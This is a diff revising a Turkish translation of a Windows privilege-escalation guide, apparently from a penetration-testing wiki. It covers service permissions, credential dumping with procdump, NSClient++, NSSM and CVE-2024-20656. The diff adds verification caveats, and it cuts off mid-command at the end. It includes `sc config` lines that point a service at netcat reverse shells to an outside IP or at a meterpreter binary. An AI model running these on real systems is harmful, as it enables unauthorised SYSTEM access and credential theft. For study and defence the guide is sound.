+Yardımcı bir süreç başlatan, okunabilir bir ASP.NET işleyicisi için istekten türetilen her değeri kimlik doğrulama, şifre çözme, doğrulama ve komut oluşturma aşamalarında izleyin. Kod çözülmüş bir belirteci `ProcessStartInfo("cmd", "/c ...")` içine ekleyen bir işleyici, kabuk meta karakterlerinin komutu değiştirmesine olanak tanıyabilir; [Microsoft, `cmd`'nin özel karakterlerini belgeliyor](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmd). Güvenilmeyen bir arayanın kodu çözülmüş değeri gerçekten etkileyebildiğini ve işleyiciye ulaşabildiğini doğrulayın; ardından etkin uygulama havuzu veya kimliğine bürünülmüş kimliği ve alt sürecin kimliğini belirleyin. Okunabilir bir kaynak kodu satırı, localhost dinleyicisi veya belirteç biçimindeki bir zayıflık tek başına ayrıcalıklı komut yürütüldüğünü kanıtlamaz. Pasif sayım sırasında sahte istekler göndermeden veya yardımcı programı çalıştırmadan kaynak kodunu ve havuz yapılandırmasını inceleyin.
 
-Windows üzerindeki bir PHP hizmetinde, istekle denetlenen ve [`include` veya `require`](https://www.php.net/manual/en/function.include.php) içine aktarılan bir yol, düşük kullanıcının yazabildiği bir PHP dosyasını worker kimliğiyle değerlendirebilir. İsteğin bu ifadeye ulaşabildiğini, çözümlenen yolun düşük kullanıcının değiştirebildiği ve worker’ın okuyabildiği bir dosyayı gösterdiğini, geçerli PHP yol kısıtlamalarının bu include işlemine izin verdiğini ve worker’ın gerçekten daha yüksek ayrıcalıklarla çalıştığını doğrulayın. Tek başına bir loopback dinleyicisi veya yazılabilir dosya bu zinciri kanıtlamaz; pasif envanter çıkarma sırasında endpoint’i çağırmadan kaynak kodunu, hizmet kimliğini ve dosya ACL’lerini inceleyin.
+Windows üzerinde çalışan bir PHP hizmetinde, istekle denetlenen ve [`include` veya `require`](https://www.php.net/manual/en/function.include.php) yönergesine geçirilen bir yol, daha düşük kullanıcının yazabildiği bir PHP dosyasını işçi sürecinin kimliği altında çalıştırabilir. İsteğin ilgili deyime ulaşabildiğini, çözümlenen yolun düşük kullanıcının değiştirebildiği ve işçi sürecinin okuyabildiği bir dosyayı gösterdiğini, geçerli PHP yol kısıtlamalarının eklemeye izin verdiğini ve işçi sürecinin gerçekten daha yüksek ayrıcalıklarla çalıştığını doğrulayın. Tek başına bir loopback dinleyicisi veya yazılabilir dosya bu zinciri kanıtlamaz; pasif sayım sırasında uç noktayı çağırmadan kaynak kodunu, hizmet kimliğini ve dosya ACL'lerini inceleyin.
 
-### Bellekten parola madenciliği
+### <span class="translation-source-anchor" id="memory-password-mining"></span>Bellekteki parolaları bulma
 
-Sysinternals’taki **procdump** aracını kullanarak çalışan bir işlemin bellek dökümünü oluşturabilirsiniz. FTP gibi hizmetlerin **kimlik bilgileri bellekte açık metin olarak bulunur**; belleği döküp kimlik bilgilerini okumayı deneyin.
+Sysinternals'ın **procdump** aracını kullanarak çalışan bir sürecin bellek dökümünü oluşturabilirsiniz. FTP gibi hizmetlerin **kimlik bilgileri bellekte açık metin olarak bulunur**; belleği döküp kimlik bilgilerini okumayı deneyin.
 
 ```bash
 procdump.exe -accepteula -ma <proc_name_tasklist>
 ```
 
-### Güvenli olmayan GUI uygulamaları
+### <span class="translation-source-anchor" id="insecure-gui-apps"></span>Güvenli olmayan GUI uygulamaları
 
-**SYSTEM olarak çalışan uygulamalar, kullanıcının CMD başlatmasına veya dizinlere göz atmasına izin verebilir.**
+**SYSTEM olarak çalışan uygulamalar, bir kullanıcının CMD başlatmasına veya dizinlere göz atmasına olanak tanıyabilir.**
 
-Örnek: "Windows Help and Support" (Windows + F1), "command prompt" aratın ve "Click to open Command Prompt" seçeneğine tıklayın.
+Örnek: "Windows Yardım ve Destek" (Windows + F1), "komut istemi" için arama yapın, "Komut İstemi'ni açmak için tıklayın" seçeneğine tıklayın
 
-### Ayrıcalıklı proje dosyası içe aktarma
+### <span class="translation-source-anchor" id="privileged-project-file-import"></span>Ayrıcalıklı proje dosyası içe aktarma
 
-Daha düşük ayrıcalıklı bir kullanıcının yazabildiği bir bırakma dizinindeki projeleri otomatik olarak açan bir uygulama, içe aktarıcının hesabı altında bir girdi güven sınırını aşar. **Yazılabilir tam yolu**, bu yolu açan işlemi veya görevi, etkin kimliğini ve ayrıştırıcı derlemesini inceleyin. [Geçmişteki bir Ghidra proje açma/geri yükleme sorunu](https://github.com/NationalSecurityAgency/ghidra/issues/71), proje meta verilerinde XML harici varlıklarının kullanılmasına izin veriyordu; Windows'taki bir ağ varlığı, [giden SMB ve NTLM ilkesi](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-ntlm-blocking) izin veriyorsa içe aktaran hesaptan kimlik doğrulama isteğine yol açabilirdi. Bu, kimlik bilgilerinin açığa çıkmasına yönelik bir bulgudur; doğrudan yönetici erişimi sağlamaz: yanıtın ayrı bir yetkili veya savunmasız yol üzerinden kullanılabilmesi gerekir ve güncel derlemeler gerçek yama durumlarına göre değerlendirilmelidir. Pasif keşif sırasında hazırlanmış bir projeyi açmayın; içe aktarma iş akışını ve ACL'leri inceleyin.
+Daha düşük yetkili bir kullanıcının yazabildiği bir bırakma dizinindeki projeleri otomatik olarak açan bir uygulama, içe aktarıcı hesabı kapsamında bir girdi güven sınırını aşar. **Yazılabilir tam yolu**, onu açan işlemi veya görevi, etkin kimliğini ve ayrıştırıcı derlemesini inceleyin. [Tarihî bir Ghidra proje açma/geri yükleme sorunu](https://github.com/NationalSecurityAgency/ghidra/issues/71), proje meta verilerinde XML harici varlıklarının kullanılmasına izin veriyordu; Windows'ta bir ağ varlığı, [giden SMB ve NTLM ilkesi](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-ntlm-blocking) izin veriyorsa içe aktaran hesabının kimlik bilgileriyle kimlik doğrulamaya neden olabilir. Bu, kimlik bilgilerinin açığa çıkabileceğine dair bir işarettir; doğrudan yönetici erişimi anlamına gelmez: yanıtın ayrı bir yetkili veya savunmasız yol üzerinden kullanılabilir olması gerekir ve güncel derlemeler gerçek yama durumlarına göre değerlendirilmelidir. Pasif inceleme sırasında özel hazırlanmış bir projeyi açmayın; içe aktarma iş akışını ve ACL'leri inceleyin.
 
-## Hizmetler
+## <span class="translation-source-anchor" id="services"></span>Hizmetler
 
-Service Control Manager (SCM) nesnesinin [`SC_MANAGER_CREATE_SERVICE` hakkı](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights), mevcut bir hizmet üzerindeki haklardan ayrıdır. Bu hak için salt okunur bir [`OpenSCManager` erişim isteğinin](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-openscmanagerw) başarılı olması, incelemeye değer bir bulgudur; yeni bir hizmetin çalıştırılabileceğinin kanıtı değildir. [`CreateService` bir tanıtıcı döndürür](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicew); bu tanıtıcı, oluşturma sırasında istenen hizmet erişim haklarına sahiptir. Hizmeti daha sonra yeniden açmak ayrı bir erişim denetimi gerçekleştirir ve ilk tanıtıcı kullanılabilir olsa bile başarısız olabilir. Etkin yerel veya uzak belirteci, tanıtıcıya verilen hakları, hizmet hesabını, başlatma ilkesini ve yürütülebilir dosyanın yolunu ayrı ayrı doğrulayın. Pasif keşif sırasında hizmet oluşturmayın veya başlatmayın.
+Hizmet Denetim Yöneticisi (SCM) nesnesinin [`SC_MANAGER_CREATE_SERVICE` hakkı](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights), mevcut bir hizmet üzerindeki haklardan ayrıdır. Bu hak için salt okunur bir [`OpenSCManager` erişim isteğinin](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-openscmanagerw) başarılı olması, incelenmesi gereken bir bulgudur; yeni bir hizmetin çalıştırılabileceğinin kanıtı değildir. [`CreateService` bir tanıtıcı döndürür](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicew); bu tanıtıcı, oluşturma sırasında istenen hizmet erişim haklarını taşır; hizmeti daha sonra yeniden açmak ayrı bir erişim denetimi gerçekleştirir ve özgün tanıtıcı kullanılabilir olsa bile başarısız olabilir. Etkin yerel veya uzak belirteci, tanıtıcıya verilen hakları, hizmet hesabını, başlatma ilkesini ve yürütülebilir dosya yolunu ayrı ayrı doğrulayın. Pasif inceleme sırasında hizmet oluşturmayın veya başlatmayın.
 
-Uzak hizmet kurulum yolunda, söz konusu SCM haklarını hedefte aynı **ağ oturum açma bilgileriyle** yazılabilen bir paylaşımla, paylaşımın temelindeki NTFS ACL'siyle ve hizmet hesabının çalıştırabileceği yerel bir yürütülebilir dosya yoluyla ilişkilendirin. Alışılmadık ölçüde geniş SCM hakları ve dosya yerleştirme yolu birlikte mevcutsa, yönetici olmayan bir hesap bu sınırı aşabilir; yönetim paylaşımı zorunlu değildir. Paylaşıma yazma erişimi tek başına veya hizmet oluşturma hakkına ilişkin bulgu tek başına, yeni hizmetin daha yüksek ayrıcalıklı bir kimlikle başlayabileceğini göstermez.
+Uzak bir hizmet yükleme yolu için bu SCM haklarını, hedefte **aynı ağ oturum açma** işleminin yazabildiği bir paylaşımla, paylaşımın temelindeki NTFS ACL'siyle ve hizmet hesabının çalıştırabileceği yerel bir yürütülebilir dosya yoluyla ilişkilendirin. Olağan dışı derecede geniş SCM haklarıyla dosya yerleştirme yolu birlikte mevcutsa yönetici olmayan bir hesap bu sınırı aşabilir; yönetim paylaşımı zorunlu bir ön koşul değildir. Yalnızca paylaşıma yazma erişimi veya tek başına SCM hizmet oluşturma bulgusu, yeni hizmetin daha yüksek bir kimlikle başlatılabileceğini kanıtlamaz.
 
-Mevcut bir hizmet, yardımcı dosya `ImagePath` içinde belirtilmemiş olsa bile başlangıçta, kapanışta veya başka bir yaşam döngüsü olayında yardımcı bir yürütülebilir dosyayı çağırabilir. Yardımcı dosyanın adı daha düşük ayrıcalıklı bir kullanıcının yazabildiği bir dizinde çözümleniyorsa ve hizmet daha yüksek ayrıcalıklı bir kimlikle çalışıyorsa, eksik dosya koşullu bir değiştirme adayıdır. **Hizmetin gerçek kodunu veya belgelenmiş yardımcı çağrısını**, çözümlenen yürütülebilir dosya yolunu ve arama sırasını, dizin oluşturma haklarını, hizmet kimliğini ve kullanılabilir bir yaşam döngüsü tetikleyicisini doğrulayın. Yazılabilir bir hizmet dizini veya eksik bir dosya tek başına, hizmetin bu dosyayı yüklediğini göstermez; pasif inceleme sırasında hizmeti başlatmayın veya durdurmayın.
+Mevcut bir hizmet, yardımcı dosya `ImagePath` içinde bulunmasa bile başlangıçta, kapanışta veya başka bir yaşam döngüsü olayında yardımcı bir yürütülebilir dosyayı çağırabilir. Yardımcı dosya adı, daha düşük yetkili bir kullanıcının yazabildiği bir dizine çözümleniyorsa ve hizmet daha yüksek bir kimlikle çalışıyorsa, eksik yardımcı dosya koşullu bir değiştirme adayıdır. **Gerçek hizmet kodunu veya belgelenmiş yardımcı çağrısını**, çözümlenen yürütülebilir dosya yolunu ve arama sırasını, dizin oluşturma haklarını, hizmet kimliğini ve kullanılabilir bir yaşam döngüsü tetikleyicisini doğrulayın. Yazılabilir bir hizmet dizini veya eksik bir dosya tek başına, hizmetin dosyayı yüklediğini kanıtlamaz; pasif inceleme hizmeti başlatmamalı veya durdurmamalıdır.
 
-Mevcut bir hizmet için [`SERVICE_START`, `StartService`'e bağımsız değişken sağlamaya izin verir](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-startservicew); bu hak [`SERVICE_CHANGE_CONFIG`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) hakkından ayrıdır. Başlatma erişimini yalnızca bir denetim hakkından fazlası olarak değerlendirmeden önce hizmetin kodunu veya belgelenmiş arayüzünü inceleyin. Hizmet, çağıranın seçtiği bir bağımsız değişkeni günlük veya dışa aktarma yolu olarak kullanıyorsa hizmet kimliğini, bağımsız değişkenden dosyaya yazma akışını, yol kısıtlamalarını ve **oluşturulan dosyanın** izinlerini doğrulayın. Korumalı bir dizine yazma, yalnızca ayrı bir ayrıcalıklı tüketici veya bu dosyayı kabul eden bir yükleyici varsa ayrıcalık yükseltmeye dönüşebilir; yazılabilir bir günlük veya başlatma hakkı tek başına yeterli değildir. Pasif envanter sırasında hizmeti başlatmayın veya test dosyası oluşturmayın.
+Mevcut bir hizmet için [`SERVICE_START`, `StartService`'e bağımsız değişkenler sağlanmasına izin verir](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-startservicew); bu, [`SERVICE_CHANGE_CONFIG`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) hakkından ayrıdır. Başlatma erişimini yalnızca bir denetim hakkı olarak görmeden önce hizmetin kodunu veya belgelenmiş arayüzünü inceleyin. Çağıranın seçtiği bir bağımsız değişkeni günlük ya da dışa aktarma yolu olarak kullanıyorsa hizmet kimliğini, bağımsız değişkenden yazma işlemine giden akışı, yol kısıtlamalarını ve **oluşturulan dosyanın** izinlerini doğrulayın. Korunan bir dizine yazma işlemi, ancak bu dosyayı kabul eden ayrı bir ayrıcalıklı tüketici veya yükleyici varsa ayrıcalık yükseltmeye dönüşebilir; tek başına yazılabilir bir günlük ya da başlatma hakkı yeterli değildir. Pasif envanter çıkarma sırasında hizmet başlatılmamalı veya test dosyası oluşturulmamalıdır.
 
-NSClient++ izleme aracısı için okunabilir bir `nsclient.ini`, **yapılandırma incelemesi için bir bulgudur**: web kimlik bilgilerini içerebilir; `boot.ini` ise yapılandırmayı başka bir konuma yönlendirebilir. Gerçek hizmet hesabını, WEB dinleyicisini ve erişim ilkesini, ayrıca kimliği doğrulanmış rolün ayarları veya script'leri değiştirip değiştiremeyeceğini kontrol edin. Ayrıcalıklı yürütme için ayrıca `CheckExternalScripts` (veya başka bir etkin yürütme yolu), komut kaydetme ya da değiştirme için etkin bir hak ve komutu hizmet kimliği altında çalıştıran bir tetikleyici gerekir. Yalnızca loopback adresini dinleyen bir dinleyiciye yerel kullanıcı yine de erişebilir; ancak dosya yolu, parola veya dinleyici tek başına bu hakları kanıtlamaz. Pasif keşif sırasında gizli bilgileri görüntülemeden veya web API'sini çağırmadan meta verileri ve izinleri inceleyin. Bkz. [NSClient++ dosya düzeni](https://nsclient.org/docs/concepts/file-layout/), [web ve script güvenliği yönergeleri](https://nsclient.org/docs/setup/securing/) ve [harici script yapılandırması](https://nsclient.org/docs/reference/check/CheckExternalScripts/).
+NSClient++ izleme aracısında okunabilir bir `nsclient.ini`, **yapılandırma incelemesi için bir ipucudur**: web kimlik bilgilerini içerebilir; `boot.ini` ise yapılandırmayı başka bir konuma yönlendirebilir. Gerçek hizmet hesabını, WEB dinleyicisini ve erişim ilkesini, ayrıca kimliği doğrulanmış rolün ayarları veya betikleri değiştirip değiştiremeyeceğini kontrol edin. Ayrıcalıklı yürütme için ayrıca `CheckExternalScripts` (veya etkin başka bir yürütme yolu), bir komutu kaydetme ya da değiştirme konusunda etkin bir yetki ve komutu hizmet kimliği altında çalıştıran bir tetikleyici gerekir. Yalnızca geri döngü arabirimini dinleyen bir dinleyiciye yerel bir kullanıcı yine de erişebilir; ancak dosya yolu, parola veya dinleyicinin varlığı tek başına bu hakları kanıtlamaz. Pasif envanter çıkarma sırasında sırları göstermeden veya web API'sini çağırmadan meta verileri ve izinleri inceleyin. [NSClient++ dosya düzenine](https://nsclient.org/docs/concepts/file-layout/), [web ve betik güvenliği yönergelerine](https://nsclient.org/docs/setup/securing/) ve [harici betik yapılandırmasına](https://nsclient.org/docs/reference/check/CheckExternalScripts/) bakın.
 
-`ImagePath` değeri `nssm.exe` olan bir hizmette, hizmetin gerçekten hangi hesapla çalıştığını ve `HKLM\SYSTEM\CurrentControlSet\Services\<name>\Parameters\Application` değerini inceleyin: [NSSM, alt uygulamayı burada saklar](https://git.nssm.cc/nssm/nssm/src/96e7f4484a3dc962482c240909fd52b0e0226a60/registry.h); `AppDirectory` ise yapılandırılmış çalışma dizinidir. Sarmalayıcının izinlerini hizmet sınırının tamamı olarak değerlendirmeden önce alt yürütülebilir dosyanın ve üst dizinlerinin ACL'lerini kontrol edin. Alt uygulamanın sunduğu yerel bir WCF veya SOAP uç noktası ayrı bir inceleme bulgusudur: daha düşük ayrıcalıklı kullanıcının dinleyiciye erişebildiğini, ilgili işlemin kullanıcının girdisini kabul ettiğini ve hizmet alt uygulamasının güvenli olmayan işlemi daha yüksek ayrıcalıklı bir kimlikle yürüttüğünü doğrulayın. Hizmet hesabı, uç nokta URL'si veya yazılabilir bir yol tek başına ayrıcalık yükseltmeyi kanıtlamaz; pasif keşif sırasında hizmet işlemlerini çağırmayın.
+`ImagePath` değeri `nssm.exe` olan bir hizmet için, hizmetin gerçekten hangi hesapla çalıştığını ve `HKLM\SYSTEM\CurrentControlSet\Services\<name>\Parameters\Application` değerini inceleyin: [NSSM, alt uygulamayı burada saklar](https://git.nssm.cc/nssm/nssm/src/96e7f4484a3dc962482c240909fd52b0e0226a60/registry.h); `AppDirectory` ise yapılandırılmış çalışma dizinidir. Sarmalayıcının izinlerini hizmetin tüm güvenlik sınırı olarak görmeden önce alt yürütülebilir dosyayı ve üst dizinin ACL'lerini kontrol edin. Bu alt süreç tarafından sunulan yerel bir WCF veya SOAP uç noktası ayrı bir inceleme ipucudur: daha düşük ayrıcalıklı kullanıcının dinleyiciye erişebildiğini, ilgili işlemin tam olarak kullanıcının girdisini kabul ettiğini ve hizmet alt sürecinin güvenli olmayan işlemi daha yüksek bir kimlikle yürüttüğünü doğrulayın. Hizmet hesabı, uç nokta URL'si veya yazılabilir bir yol tek başına ayrıcalık yükseltmeyi kanıtlamaz; pasif envanter çıkarma sırasında hizmet işlemlerini çağırmaktan kaçının.
 
-Özel bir WCF işleminde, çağıranın denetimindeki bir dizgenin herhangi bir PowerShell runspace'ine aktarılıp aktarılmadığını izleyin. [`Pipeline.Commands.AddScript` script metni ekler](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.commandcollection.addscript), [`Pipeline.Invoke` ise pipeline'ı çalıştırır](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.pipeline.invoke). [Windows aktarım kimlik bilgileri kullanan bir `netTcpBinding`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/wcf/transport-of-nettcpbinding) istemcinin kimliğini doğrular; ancak **belirli** işlemi çağırma yetkisi ve runspace'in etkin kimliği ayrıca denetlenmelidir. Daha düşük ayrıcalıklı çağıranın girdisinden daha yüksek ayrıcalıklı hizmet kimliği altında `AddScript`'e giden bir yol, kod yürütme sınırıdır; dinleme yapan bir port, kimliği doğrulanmış bir istemci veya ilgisiz bir derlemedeki kullanılmayan bir yöntem tek başına kanıt değildir. Keşif sırasında uç noktayı çağırmadan dağıtılmış hizmeti, sözleşmeyi, yetkilendirme ve kimliğe bürünme ayarlarını statik olarak inceleyin.
+Özel bir WCF işlemi için, çağıranın denetlediği bir dizenin herhangi bir PowerShell runspace'ine aktarılıp aktarılmadığını izleyin. [`Pipeline.Commands.AddScript` betik metni ekler](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.commandcollection.addscript), ve [`Pipeline.Invoke` işlem hattını çalıştırır](https://learn.microsoft.com/en-us/dotnet/api/system.management.automation.runspaces.pipeline.invoke). Bir [Windows aktarım kimlik bilgilerine sahip `netTcpBinding`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/wcf/transport-of-nettcpbinding) istemcinin kimliğini doğrular, ancak bu **belirli** işlemi çağırma yetkisi ve runspace'in etkin kimliği ayrıca denetlenmelidir. Daha düşük ayrıcalıklı bir çağıranın girdisinden daha yüksek bir hizmet kimliği altında `AddScript`'e uzanan bir yol, kod yürütme sınırıdır; dinleme yapan bir bağlantı noktası, kimliği doğrulanmış bir istemci veya ilgisiz bir derlemedeki kullanılmayan bir yöntem tek başına kanıt değildir. Envanter çıkarma sırasında uç noktayı çağırmadan dağıtılmış hizmeti, sözleşmeyi, yetkilendirmeyi ve kimliğe bürünme ayarlarını statik olarak inceleyin.
 
-Service Triggers, Windows'un belirli koşullar oluştuğunda (adlandırılmış pipe/RPC uç noktası etkinliği, ETW olayları, IP kullanılabilirliği, aygıt bağlanması, GPO yenilemesi vb.) bir hizmeti başlatmasını sağlar. SERVICE_START hakları olmadan bile, tetikleyicilerini etkinleştirerek ayrıcalıklı hizmetleri çoğu zaman başlatabilirsiniz. Keşif ve etkinleştirme tekniklerini burada bulabilirsiniz:
+Hizmet Tetikleyicileri, belirli koşullar oluştuğunda Windows'un bir hizmeti başlatmasını sağlar (adlandırılmış kanal/RPC uç noktası etkinliği, ETW olayları, IP kullanılabilirliği, aygıt bağlanması, GPO yenilemesi vb.). SERVICE_START hakları olmasa bile, tetikleyicilerini etkinleştirerek ayrıcalıklı hizmetleri çoğu zaman başlatabilirsiniz. Burada envanter çıkarma ve etkinleştirme tekniklerini görebilirsiniz:
 
 -
 {{#ref}}
 service-triggers.md
 {{#endref}}
 
-### Visual Studio tanılama toplayıcı hizmeti
+### <span class="translation-source-anchor" id="visual-studio-diagnostic-collector-service"></span>Visual Studio tanılama toplayıcısı hizmeti
 
-C/C++ araçlarını içeren Visual Studio kurulumlarında, `LocalSystem` olarak çalışacak şekilde yapılandırılmış bir tanılama hizmeti olan `VSStandardCollectorService150` bulunabilir. [CVE-2024-20656](https://www.mdsec.co.uk/2024/01/cve-2024-20656-local-privilege-escalation-in-vsstandardcollectorservice150-service/), hizmetin DACL sıfırlamasını başka yere yönlendirmek için bir junction ve object-manager-link yarış koşulundan yararlandı. Gösterilen ayrıcalık yükseltme yöntemi ayrıca kullanılabilir bir Visual Studio Setup WMI Provider MSI onarım yolunu ve `C:\ProgramData\Microsoft\VisualStudio\SetupWMI\MofCompiler.exe` hedefini gerektiriyordu. Bu bileşen Ocak 2024'te düzeltildi.
+C/C++ araçlarını içeren Visual Studio kurulumlarında, `VSStandardCollectorService150` adlı ve `LocalSystem` olarak çalışacak şekilde yapılandırılmış bir tanılama hizmeti bulunabilir. [CVE-2024-20656](https://www.mdsec.co.uk/2024/01/cve-2024-20656-local-privilege-escalation-in-vsstandardcollectorservice150-service/), bir hizmetin DACL sıfırlama işlemini başka yöne yönlendirmek için bir junction ve nesne yöneticisi bağlantısı yarış durumu kullandı. Gösterilen ayrıcalık yükseltme işlemi için kullanılabilir bir Visual Studio Setup WMI Provider MSI onarım yolu ve onun `C:\ProgramData\Microsoft\VisualStudio\SetupWMI\MofCompiler.exe` hedefi de gerekiyordu. Bileşen Ocak 2024'te düzeltildi.
 
-Pasif ön inceleme için bu hizmetin hesabını ve ikili dosya yolunu inceleyin, Setup WMI derleyici yolunun mevcut olup olmadığını kontrol edin ve yüklenen bileşenin yama durumunu doğrulayın. Bir hizmet kaydı, Visual Studio ürün sürümü veya derleyici dosyası tek başına ana makinenin savunmasız olduğunu göstermez. İnceleme sırasında hizmeti başlatmak veya onarım çalıştırmak gerekmez.
+Pasif ön inceleme için yalnızca bu hizmetin hesabını ve ikili dosya yolunu inceleyin, Setup WMI derleyici yolunun mevcut olup olmadığını kontrol edin ve yüklü bileşenin yama durumunu doğrulayın. Bir hizmet girdisi, Visual Studio ürün sürümü veya derleyici dosyası tek başına ana bilgisayarın güvenlik açığına sahip olduğunu göstermez. İnceleme sırasında hizmeti başlatmak veya onarım çalıştırmak gerekmez.
 
 Hizmetlerin listesini alın:
 
@@ -736,15 +737,15 @@ sc query
 Get-Service
 ```
 
-### İzinler
+### <span class="translation-source-anchor" id="permissions"></span>İzinler
 
-Bir hizmet hakkında bilgi edinmek için **sc** kullanabilirsiniz.
+Bir hizmet hakkında bilgi almak için **sc** kullanabilirsiniz
 
 ```bash
 sc qc <service_name>
 ```
 
-Her hizmet için gereken ayrıcalık düzeyini kontrol etmek üzere _Sysinternals_'tan **accesschk** binary'sinin bulunması önerilir.
+Her hizmet için gereken ayrıcalık düzeyini kontrol etmek üzere _Sysinternals_ 'tan **accesschk** ikili dosyasını edinmeniz önerilir.
 
 ```bash
 accesschk.exe -ucqv <Service_Name> #Check rights for different groups
@@ -761,12 +762,12 @@ accesschk.exe -uwcqv "Todos" * /accepteula ::Spanish version
 
 [XP için accesschk.exe dosyasını buradan indirebilirsiniz](https://github.com/ankh2054/windows-pentest/raw/master/Privelege/accesschk-2003-xp.exe)
 
-### Servisi etkinleştirme
+### <span class="translation-source-anchor" id="enable-service"></span>Hizmeti etkinleştirme
 
 Bu hatayı alıyorsanız (örneğin SSDPSRV ile):
 
 _Sistem hatası 1058 oluştu._\
-_Hizmet başlatılamıyor; çünkü devre dışı veya etkinleştirilmiş cihazlarla ilişkilendirilmemiş._
+_Hizmet başlatılamıyor; devre dışı bırakılmış veya etkin aygıtlarla ilişkili değil._
 
 Şunu kullanarak etkinleştirebilirsiniz:
 
@@ -775,7 +776,7 @@ sc config SSDPSRV start= demand
 sc config SSDPSRV obj= ".\LocalSystem" password= ""
 ```
 
-**upnphost hizmetinin çalışması için SSDPSRV'ye bağlı olduğunu dikkate alın (XP SP1 için)**
+**Hizmetin çalışması için upnphost'un SSDPSRV'ye bağlı olduğunu unutmayın (XP SP1 için)**
 
 **Bu soruna yönelik başka bir geçici çözüm** şunu çalıştırmaktır:
 
@@ -783,9 +784,9 @@ sc config SSDPSRV obj= ".\LocalSystem" password= ""
 sc.exe config usosvc start= auto
 ```
 
-### **Servis ikili dosya yolunu değiştirme**
+### <span class="translation-source-anchor" id="modify-service-binary-path"></span>**Hizmetin ikili dosya yolunu değiştirme**
 
-"Kimliği doğrulanmış kullanıcılar" grubunun bir hizmet üzerinde **SERVICE_ALL_ACCESS** sahibi olduğu senaryoda, hizmetin yürütülebilir ikili dosyasını değiştirmek mümkündür. **sc**'yi değiştirmek ve yürütmek için:
+"Authenticated users" grubu bir hizmet üzerinde **SERVICE_ALL_ACCESS** sahibiyse, hizmetin yürütülebilir ikili dosyasını değiştirmek mümkündür. Değiştirmek ve çalıştırmak için **sc** kullanın:
 
 ```bash
 sc config <Service_Name> binpath= "C:\nc.exe -nv 127.0.0.1 9988 -e C:\WINDOWS\System32\cmd.exe"
@@ -795,29 +796,29 @@ sc config <Service_Name> binpath= "cmd \c C:\Users\nc.exe 10.10.10.10 4444 -e cm
 sc config SSDPSRV binpath= "C:\Documents and Settings\PEPE\meter443.exe"
 ```
 
-### Hizmeti yeniden başlat
+### <span class="translation-source-anchor" id="restart-service"></span>Hizmeti yeniden başlatma
 
 ```bash
 wmic service NAMEOFSERVICE call startservice
 net stop [service name] && net start [service name]
 ```
 
-Ayrıcalıklar çeşitli izinler aracılığıyla yükseltilebilir:
+Çeşitli izinler aracılığıyla ayrıcalıklar yükseltilebilir:
 
-- **SERVICE_CHANGE_CONFIG**: Servis binary dosyasının yeniden yapılandırılmasına izin verir.
-- **WRITE_DAC**: İzinlerin yeniden yapılandırılmasını sağlar ve servis yapılandırmalarını değiştirme olanağı sunar.
-- **WRITE_OWNER**: Sahipliğin alınmasına ve izinlerin yeniden yapılandırılmasına olanak tanır.
-- **GENERIC_WRITE**: Servis yapılandırmalarını değiştirme yeteneğini devralır.
-- **GENERIC_ALL**: Servis yapılandırmalarını değiştirme yeteneğini de devralır.
+- **SERVICE_CHANGE_CONFIG**: Hizmetin ikili dosyasının yeniden yapılandırılmasına olanak tanır.
+- **WRITE_DAC**: İzinlerin yeniden yapılandırılmasını sağlar; bu da hizmet yapılandırmalarının değiştirilmesine olanak tanır.
+- **WRITE_OWNER**: Sahiplik edinmeye ve izinleri yeniden yapılandırmaya olanak tanır.
+- **GENERIC_WRITE**: Hizmet yapılandırmalarını değiştirme yetkisini de kapsar.
+- **GENERIC_ALL**: Hizmet yapılandırmalarını değiştirme yetkisini de kapsar.
 
-Bu güvenlik açığının tespiti ve istismarı için _exploit/windows/local/service_permissions_ kullanılabilir.
+Bu güvenlik açığını tespit etmek ve istismar etmek için _exploit/windows/local/service_permissions_ kullanılabilir.
 
-### Servis binary dosyalarının zayıf izinleri
+### <span class="translation-source-anchor" id="services-binaries-weak-permissions"></span>Hizmet ikili dosyalarında zayıf izinler
 
-Bir servis **`LocalSystem`**, **`LocalService`**, **`NetworkService`** veya ayrıcalıklı bir domain hesabı olarak çalışıyorsa ve **düşük ayrıcalıklı kullanıcılar servis EXE dosyasını ya da üst klasörünü değiştirebiliyorsa**, servis çoğu zaman **binary dosyası değiştirilip servis yeniden başlatılarak** ele geçirilebilir.
+Bir hizmet **`LocalSystem`**, **`LocalService`**, **`NetworkService`** veya ayrıcalıklı bir etki alanı hesabı olarak çalışıyor ancak **düşük ayrıcalıklı kullanıcılar hizmet EXE dosyasını veya üst klasörünü değiştirebiliyorsa**, hizmet çoğu zaman **ikili dosya değiştirilip hizmet yeniden başlatılarak** ele geçirilebilir.
 
-**Bir servis tarafından çalıştırılan binary dosyasını değiştirebiliyor musunuz** veya binary dosyasının bulunduğu **klasör üzerinde yazma izinleriniz var mı kontrol edin** ([**DLL Hijacking**](dll-hijacking/index.html))**.**\
-Bir servis tarafından çalıştırılan tüm binary dosyalarını **wmic** (system32 içinde değil) kullanarak listeleyebilir ve izinlerinizi **icacls** ile kontrol edebilirsiniz:
+**Bir hizmet tarafından çalıştırılan ikili dosyayı değiştirip değiştiremeyeceğinizi** veya ikili dosyanın bulunduğu klasörde **yazma izninizin olup olmadığını** kontrol edin ([**DLL ele geçirme**](dll-hijacking/index.html)).\
+Bir hizmet tarafından çalıştırılan her ikili dosyayı **wmic** (system32 içinde değildir) ile bulabilir ve **icacls** kullanarak izinlerinizi kontrol edebilirsiniz:
 
 ```bash
 for /f "tokens=2 delims='='" %a in ('wmic service list full^|find /i "pathname"^|find /i /v "system32"') do @echo %a >> %temp%\perm.txt
